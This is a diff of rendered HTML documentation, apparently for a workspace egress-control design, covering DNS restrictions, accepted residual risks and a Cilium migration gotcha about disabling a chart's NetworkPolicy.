+<li>DNS goes only to the workspace resolver: the internet rule skips ports 53 and 853, and with Cilium the internal deny also denies DNS to the world (G30 closed for plain DNS; DNS over HTTPS on 443 remains possible).</li>
 <li>There is no DNS query body inspection. This is accepted residual risk (G14): no code path inspects outbound HTTP request bodies either.</li>
 </ul>
 <h3 id="operator-mitigations">Operator mitigations<a class="headerlink" href="#operator-mitigations" title="Permanent link">&para;</a></h3>
@@ -3359,8 +3519,8 @@
 </div>
 <h3 id="the-cilium-migration-gotcha">The Cilium migration gotcha<a class="headerlink" href="#the-cilium-migration-gotcha" title="Permanent link">&para;</a></h3>
 <p>When migrating to Cilium with FQDN-based egress, you <strong>must</strong> disable the chart's <code>workspaceEgress</code> NP:</p>
-<div class="language-yaml highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
-</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a><span class="w">  </span><span class="nt">workspaceEgress</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">false</span><span class="w">   </span><span class="c1"># let Cilium CNP own egress</span>
+<div class="language-yaml highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="nt">networkPolicy</span><span class="p">:</span>
+</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="w">  </span><span class="nt">workspaceEgress</span><span class="p">:</span><span class="w"> </span><span class="l l-Scalar l-Scalar-Plain">false</span><span class="w">   </span><span class="c1"># let Cilium CNP own egress</span>
 </span></code></pre></div>
 <p>Kubernetes NetworkPolicy unions allow rules across ALL policies attached to a pod. The chart's NP allows <code>0.0.0.0/0</code> (minus RFC1918), which would union with your Cilium FQDN allowlist to produce "allow everything public" — defeating the FQDN policy. This was discovered during the 2026-07-02 Cilium migration (documented in <code>ops-prod/docs/runbooks/cilium-migration.md</code> gotcha #10).</p>
 <hr />
@@ -3436,7 +3596,7 @@
     <span class="md-icon" title="Last update">
       <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M21 13.1c-.1 0-.3.1-.4.2l-1 1 2.1 2.1 1-1c.2-.2.2-.6 0-.8l-1.3-1.3c-.1-.1-.2-.2-.4-.2m-1.9 1.8-6.1 6V23h2.1l6.1-6.1zM12.5 7v5.2l4 2.4-1 1L11 13V7zM11 21.9c-5.1-.5-9-4.8-9-9.9C2 6.5 6.5 2 12 2c5.3 0 9.6 4.1 10 9.3-.3-.1-.6-.2-1-.2s-.7.1-1 .2C19.6 7.2 16.2 4 12 4c-4.4 0-8 3.6-8 8 0 4.1 3.1 7.5 7.1 7.9l-.1.2z"/></svg>
     </span>
-    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-timeago" title="September 16, 2026 05:37:00 UTC"><span class="timeago" datetime="2026-09-16T05:37:00+00:00" locale="en"></span></span><span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_date" title="September 16, 2026 05:37:00 UTC">2026-09-16</span>
+    <span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-timeago" title="January 2, 2027 02:25:32 UTC"><span class="timeago" datetime="2027-01-02T02:25:32+00:00" locale="en"></span></span><span class="git-revision-date-localized-plugin git-revision-date-localized-plugin-iso_date" title="January 2, 2027 02:25:32 UTC">2027-01-02</span>
   </span>
 
     
